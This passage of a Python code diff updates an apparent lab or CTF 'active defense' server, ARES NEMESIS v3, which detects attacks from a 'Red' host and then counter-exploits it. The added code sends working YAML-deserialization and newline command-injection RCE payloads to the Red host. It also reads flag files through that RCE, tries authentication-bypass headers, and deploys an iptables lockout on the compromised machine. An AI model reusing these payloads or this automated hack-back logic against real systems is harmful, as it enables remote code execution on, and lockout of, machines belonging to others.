             if 'uid=' in body or len(body) > 5:
                 return True, body[:200]
     return False, ''
+
+
+def capture_red_flag(exploit_vuln) -> str:
+    """After RCE, attempt to read /flag.txt from Red and store it."""
+    log.info('  [FLAG] Attempting to capture Red flag via /flag.txt...')
+
+    flag_paths = ['/flag.txt', '/app/flag.txt', '/var/www/html/flag.txt',
+                  '/root/flag.txt', '/home/flag.txt', '/tmp/flag.txt',
+                  '/opt/flag.txt']
+
+    for fpath in flag_paths:
+        ok, output = exploit_red_cmdi(exploit_vuln, f'cat {fpath}')
+        if ok and output.strip() and len(output.strip()) > 3:
+            flag_content = output.strip()
+            # Filter out noise -- flag usually contains specific patterns
+            if 'No such file' not in flag_content and 'Permission denied' not in flag_content:
+                log.critical(f'  [FLAG CAPTURED] Red flag from {fpath}: {flag_content[:80]}')
+                STATE['red_flag'] = flag_content
+                log_event('flag', f'RED FLAG CAPTURED from {fpath}', 'critical',
+                          {'path': fpath, 'flag': flag_content[:100]})
+                return flag_content
+
+    # Also try direct HTTP access
+    base = f'http://{RED_HOST}:{RED_PORT}'
+    for web_path in ['/flag.txt', '/flag', '/api/flag']:
+        code, body = http_get(f'{base}{web_path}')
+        if code == 200 and body.strip() and len(body.strip()) > 3:
+            log.critical(f'  [FLAG CAPTURED] Red flag via HTTP {web_path}: {body.strip()[:80]}')
+            STATE['red_flag'] = body.strip()
+            log_event('flag', f'RED FLAG CAPTURED via HTTP {web_path}', 'critical',
+                      {'path': web_path, 'flag': body.strip()[:100]})
+            return body.strip()
+
+    # Try with auth bypass headers
+    for web_path in ['/flag.txt', '/flag', '/api/flag', '/admin/flag']:
+        code, body = http_get(f'{base}{web_path}', extra_headers={
+            'X-Forwarded-For': '127.0.0.1', 'X-Admin': 'true'
+        })
+        if code == 200 and body.strip() and len(body.strip()) > 3:
+            if 'error' not in body.lower() and 'not found' not in body.lower():
+                log.critical(f'  [FLAG CAPTURED] Red flag via auth-bypass {web_path}: {body.strip()[:80]}')
+                STATE['red_flag'] = body.strip()
+                log_event('flag', f'RED FLAG CAPTURED via auth-bypass {web_path}', 'critical',
+                          {'path': web_path, 'flag': body.strip()[:100]})
+                return body.strip()
+
+    log.warning('  [FLAG] Could not capture Red flag from any path')
+    return ''
 
 
 def deploy_iptables_lockout_via_rce(exploit_vuln) -> bool:
@@ -1004,7 +2024,7 @@ def deploy_iptables_lockout_via_rce(exploit_vuln) -> bool:
 
 
 def active_defense_lockout():
-    """Full pipeline: detect -> scan -> exploit -> lockout -> PQC key management."""
+    """Full pipeline: detect -> scan (14 techniques) -> exploit -> flag capture -> lockout -> PQC."""
     global DEFENSE_RUNNING
     with DEFENSE_LOCK:
         if STATE['red_locked'] or DEFENSE_RUNNING:
@@ -1012,28 +2032,38 @@ def active_defense_lockout():
         DEFENSE_RUNNING = True
 
     STATE['phase'] = 'SCANNING'
-    log_event('status', 'ACTIVE DEFENSE INITIATED - scanning Red target', 'critical')
+    log_event('status', 'ACTIVE DEFENSE INITIATED - scanning Red with 14 zero-day techniques', 'critical')
     log.critical('=' * 60)
     log.critical('  INITIATING ACTIVE DEFENSE SEQUENCE')
     log.critical(f'  Target: {RED_HOST}:{RED_PORT}')
+    log.critical('  Arsenal: 14 confirmed zero-day techniques')
     log.critical('=' * 60)
 
     time.sleep(3)
 
-    # Phase 1: Scan Red for vulnerabilities
-    log.info('Phase 1: Vulnerability scan...')
+    # Phase 1: Scan Red with ALL 14 techniques
+    log.info('Phase 1: Full zero-day vulnerability scan (14 techniques)...')
     vulns = scan_red_for_vulnerabilities()
 
     if not vulns:
-        log.warning('No vulnerabilities found on Red — attempting alternate methods')
+        log.warning('No vulnerabilities found on Red -- attempting last-resort methods')
+        # Last resort: try the original hardcoded fallbacks
         yaml_url = (
             f'http://{RED_HOST}:{RED_PORT}/config?data='
             f'!!python/object/apply:subprocess.check_output%20[["id"]]'
         )
         code, body = http_get(yaml_url)
         if code == 200 and 'uid=' in body:
-            vulns.append({'url': yaml_url, 'type': 'yaml_rce', 'body': body})
-            log.info('  YAML deserialization RCE found!')
+            vulns.append({'url': yaml_url, 'base_url': f'http://{RED_HOST}:{RED_PORT}/config',
+                          'param': 'data', 'type': 'yaml_rce', 'body': body, 'rce': True})
+            log.info('  YAML deserialization RCE found (fallback)!')
+
+        cmdi_url = f'http://{RED_HOST}:{RED_PORT}/diag?cmd=%0aid'
+        code, body = http_get(cmdi_url)
+        if code == 200 and 'uid=' in body:
+            vulns.append({'url': cmdi_url, 'base_url': f'http://{RED_HOST}:{RED_PORT}/diag',
+                          'param': 'cmd', 'type': 'cmdi_newline', 'body': body, 'rce': True})
+            log.info('  CMDi newline RCE found (fallback)!')
 
     if not vulns:
         log.error('Could not find exploitable vulnerability on Red')
@@ -1042,8 +2072,8 @@ def active_defense_lockout():
 
     time.sleep(3)
 
-    # Phase 2: Select and execute exploit
-    log.info('Phase 2: Exploiting vulnerability...')
+    # Phase 2: Select and execute exploit (prefer RCE)
+    log.info('Phase 2: Selecting best exploit...')
 
     rce_vulns = [v for v in vulns if v.get('rce')]
     cmdi_vulns = [v for v in vulns if 'cmdi' in v.get('type', '')]
@@ -1052,21 +2082,42 @@ def active_defense_lockout():
     exploit_type = exploit_vuln.get('type', 'unknown')
     exploit_path = exploit_vuln.get('base_url', exploit_vuln.get('url', ''))
     exploit_param = exploit_vuln.get('param', 'cmd')
-    log.info(f'  Using: {exploit_type} on {exploit_path}?{exploit_param}=')
+    technique_id = exploit_vuln.get('technique_id', 'unknown')
+    log.info(f'  Using: {exploit_type} [{technique_id}] on {exploit_path}?{exploit_param}=')
 
     # Verify RCE works
     ok, output = exploit_red_cmdi(exploit_vuln, 'hostname')
     if not ok:
-        log.error('RCE verification failed')
-        DEFENSE_RUNNING = False
-        return
+        # Try next RCE vuln if first fails
+        for alt_vuln in rce_vulns[1:]:
+            ok, output = exploit_red_cmdi(alt_vuln, 'hostname')
+            if ok:
+                exploit_vuln = alt_vuln
+                exploit_type = alt_vuln.get('type', 'unknown')
+                exploit_path = alt_vuln.get('base_url', alt_vuln.get('url', ''))
+                exploit_param = alt_vuln.get('param', 'cmd')
+                technique_id = alt_vuln.get('technique_id', 'unknown')
+                break
+        if not ok:
+            log.error('RCE verification failed on all vulns')
+            DEFENSE_RUNNING = False
+            return
 
     log.critical(f'  RCE ACHIEVED on Red: {output.strip()[:60]}')
     STATE['rce_achieved'] = True
     STATE['phase'] = 'EXPLOITING'
-    STATE['exploit_used'] = f'{exploit_type} on {exploit_path}?{exploit_param}= (ARES zero-day engine)'
-    log_event('rce', f'RCE ACHIEVED via {exploit_type} on {exploit_path}', 'critical',
-              {'path': exploit_path, 'param': exploit_param, 'type': exploit_type})
+    STATE['exploit_used'] = f'{exploit_type} [{technique_id}] on {exploit_path}?{exploit_param}= (ARES zero-day engine)'
+    log_event('rce', f'RCE ACHIEVED via {exploit_type} [{technique_id}] on {exploit_path}', 'critical',
+              {'path': exploit_path, 'param': exploit_param, 'type': exploit_type,
+               'technique_id': technique_id})
+
+    # Phase 2.5: CAPTURE THE FLAG
+    log.info('Phase 2.5: Capturing Red flag...')
+    flag = capture_red_flag(exploit_vuln)
+    if flag:
+        log.critical(f'  RED FLAG CAPTURED: {flag[:60]}')
+    else:
+        log.warning('  Flag capture unsuccessful -- continuing to lockout')
 
     time.sleep(3)
 
@@ -1080,7 +2131,7 @@ def active_defense_lockout():
         log.critical('  NEMESIS IPTABLES LOCKOUT DEPLOYED ON RED')
         log_event('lockout', 'IPTABLES LOCKOUT DEPLOYED - Red network neutralized', 'critical')
 
-    # Phase 4: PQC key management — encrypt the unlock command with AES-256-GCM
+    # Phase 4: PQC key management -- encrypt the unlock command with AES-256-GCM
     log.info('Phase 4: PQC key management (ML-KEM-1024 + AES-256-GCM + ML-DSA-65)...')
     log_event('pqc', f'Encrypting unlock command with {pqc.kem_alg} + AES-256-GCM', 'info')
 
@@ -1098,11 +2149,15 @@ def active_defense_lockout():
     log.critical('  RED TEAM LOCKED - NEMESIS ACTIVE DEFENSE COMPLETE')
     log.critical(f'  Method:      {STATE["lock_method"]}')
     log.critical(f'  Exploit:     {STATE["exploit_used"]}')
+    log.critical(f'  Technique:   {technique_id}')
     log.critical(f'  PQC KEM:     {pqc.kem_alg}')
     log.critical(f'  Symmetric:   AES-256-GCM')
     log.critical(f'  Signing:     {pqc.sig_alg}')
     log.critical(f'  Fingerprint: {pqc.fingerprint}')
     log.critical(f'  Unlock cmd:  ENCRYPTED - key on NEMESIS only')
+    log.critical(f'  Red flag:    {"CAPTURED" if STATE["red_flag"] else "NOT CAPTURED"}')
+    log.critical(f'  Vulns found: {len(vulns)} ({sum(1 for v in vulns if v.get("rce"))} RCE)')
+    log.critical(f'  Techniques:  {STATE["techniques_tried"]} tried, {STATE["techniques_succeeded"]} hits')
     log.critical('=' * 60)
 
 
@@ -1142,9 +2197,9 @@ def admin_unlock_red():
     }
 
 
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
 #  HTTP SERVER
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
 
 class PurpleHandler(BaseHTTPRequestHandler):
 
@@ -1152,7 +2207,7 @@ class PurpleHandler(BaseHTTPRequestHandler):
         client_ip = self.client_address[0]
         headers = {k.lower(): v for k, v in self.headers.items()}
 
-        # ── Dashboard & API endpoints (no threat detection) ──
+        # -- Dashboard & API endpoints (no threat detection) --
         if self.path in ('/health', '/ping'):
             self._respond(200, {
                 'status': 'alive',
@@ -1161,6 +2216,7 @@ class PurpleHandler(BaseHTTPRequestHandler):
                 'rce_achieved': STATE['rce_achieved'],
                 'lock_method': STATE['lock_method'],
                 'phase': STATE['phase'],
+                'red_flag': STATE['red_flag'],
                 'uptime': int(time.time() - START_TIME),
             })
             return
@@ -1174,6 +2230,7 @@ class PurpleHandler(BaseHTTPRequestHandler):
                 'lock_method': STATE['lock_method'],
                 'exploit_used': STATE['exploit_used'],
                 'rce_achieved': STATE['rce_achieved'],
+                'red_flag': STATE['red_flag'],
             })
             return
 
@@ -1249,7 +2306,7 @@ class PurpleHandler(BaseHTTPRequestHandler):
             self._respond(200, stats_snapshot)
             return
 
-        # ── Threat detection on all other requests ──
+        # -- Threat detection on all other requests --
         STATE['requests_seen'] += 1
         is_threat, reason, tier, confidence = detect_threat(self.path, headers, client_ip)
 
@@ -1287,16 +2344,16 @@ class PurpleHandler(BaseHTTPRequestHandler):
             })
             STATE['blocked_attacks'] = STATE['blocked_attacks'][-50:]
 
-            # ── Apply countermeasure based on escalation level ──
+            # -- Apply countermeasure based on escalation level --
 
-            # Level 5: LOCKOUT — trigger active defense
+            # Level 5: LOCKOUT -- trigger active defense
             if level >= 5 and not STATE['red_locked'] and not DEFENSE_RUNNING:
                 log_event('status',
                           f'LOCKOUT threshold reached for {client_ip} - launching counter-strike',
                           'critical')
                 threading.Thread(target=active_defense_lockout, daemon=True).start()
                 self._respond(403, {
-                    'error': 'Threat detected — active defense initiated',
+                    'error': 'Threat detected -- active defense initiated',
                     'detected': reason,
                     'tier': tier,
                     'confidence': round(confidence, 2),
@@ -1304,13 +2361,13 @@ class PurpleHandler(BaseHTTPRequestHandler):
                 })
                 return
 
-            # Level 4: HONEYPOT — serve fake data with tracking tokens
+            # Level 4: HONEYPOT -- serve fake data with tracking tokens
             if level == 4:
                 hp_code, hp_body = generate_honeypot_response(self.path, client_ip)
                 self._respond(hp_code, hp_body)
                 return
 
-            # Level 3: BLOCK — immediate 403
+            # Level 3: BLOCK -- immediate 403
             if level == 3:
                 self._respond(403, {
                     'error': 'Blocked',
@@ -1321,7 +2378,7 @@ class PurpleHandler(BaseHTTPRequestHandler):
                 })
                 return
 
-            # Level 2: TARPIT — delay then respond
+            # Level 2: TARPIT -- delay then respond
             if level == 2:
                 import random
                 delay = random.uniform(2.0, 5.0)
@@ -1336,7 +2393,7 @@ class PurpleHandler(BaseHTTPRequestHandler):
                 })
                 return
 
-            # Level 1: ALERT — log and respond normally with warning
+            # Level 1: ALERT -- log and respond normally with warning
             # Also check legacy threshold for backward compatibility
             if STATE['threats_detected'] >= THREAT_THRESHOLD and not STATE['red_locked'] and not DEFENSE_RUNNING:
                 log_event('status',
@@ -1353,7 +2410,7 @@ class PurpleHandler(BaseHTTPRequestHandler):
             })
             return
 
-        # ── Not a threat — serve legitimate endpoints ──
+        # -- Not a threat -- serve legitimate endpoints --
         # But check if this might be a bypass that should be learned from
         if _looks_suspicious(self.path):
             threading.Thread(
@@ -1395,6 +2452,10 @@ class PurpleHandler(BaseHTTPRequestHandler):
             STATE['rce_achieved'] = False
             STATE['phase'] = 'MONITORING'
             STATE['blocked_attacks'] = []
+            STATE['red_flag'] = None
+            STATE['techniques_tried'] = 0
+            STATE['techniques_succeeded'] = 0
+            STATE['vulns_found'] = []
             EVENTS.clear()
             REQUEST_WINDOW.clear()
             with LEARNED_RULES_LOCK:
@@ -1448,7 +2509,7 @@ class PurpleHandler(BaseHTTPRequestHandler):
 def _looks_suspicious(path: str) -> bool:
     """Quick heuristic check if a request that passed detection still looks suspicious.
 
-    Used to feed the learning loop — if something bypasses all 3 tiers but still
+    Used to feed the learning loop -- if something bypasses all 3 tiers but still
     looks odd, we analyze it for potential new rule generation.
     """
     decoded = urllib.parse.unquote(path).lower()
@@ -1474,16 +2535,16 @@ def _looks_suspicious(path: str) -> bool:
     return False
 
 
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
 #  ENTRYPOINT
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
 
 if __name__ == '__main__':
     Path('/app/logs').mkdir(parents=True, exist_ok=True)
 
     log.info('=' * 60)
-    log.info('  ARES NEMESIS - ACTIVE DEFENSE ENGINE v2')
-    log.info('  Multi-tier detection | Live learning | PQC lockout')
+    log.info('  ARES NEMESIS - ACTIVE DEFENSE ENGINE v3')
+    log.info('  14 zero-day techniques | Live learning | PQC lockout')
     log.info('=' * 60)
 
     # Load any previously learned rules
@@ -1496,10 +2557,11 @@ if __name__ == '__main__':
     log.info(f'Threat threshold: {THREAT_THRESHOLD} threats')
     log.info(f'Detection tiers: hardcoded({len(HARDCODED_PATTERNS)}) + learned({len(LEARNED_RULES)}) + behavioral')
     log.info(f'Escalation: ALERT -> TARPIT -> BLOCK -> HONEYPOT -> LOCKOUT')
+    log.info(f'Attack techniques: 14 (CMDi/YAML/ExprInj/AuthBypass/Token/SSTI/Upload/SSRF/LFI/SQLi/RFI/Creds/Direct/SpEL)')
     log.info(f'Crypto: {pqc.kem_alg} + AES-256-GCM + {pqc.sig_alg}')
     log.info('NEMESIS online. Waiting for threats.')
 
-    log_event('status', 'NEMESIS v2 online - multi-tier detection, live learning, PQC armed', 'info')
+    log_event('status', 'NEMESIS v3 online - 14 zero-day techniques, multi-tier detection, live learning, PQC armed', 'info')
     log_event('pqc', f'ML-KEM-1024 + AES-256-GCM + ML-DSA-65 ready - fingerprint {pqc.fingerprint}', 'info')
 
     server = HTTPServer(('0.0.0.0', MY_PORT), PurpleHandler)
